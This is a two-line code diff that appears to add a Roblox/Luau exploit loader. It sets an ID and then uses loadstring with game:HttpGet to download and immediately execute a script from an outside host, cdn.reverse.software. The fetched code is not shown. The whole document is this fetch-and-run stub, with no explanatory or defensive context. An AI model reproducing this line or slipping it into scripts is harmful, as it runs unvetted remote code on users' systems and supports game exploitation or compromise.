@@ -1,0 +1,2 @@
+ID="35c8ebd1-12ce-4c13-9876-8161a45628f3";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
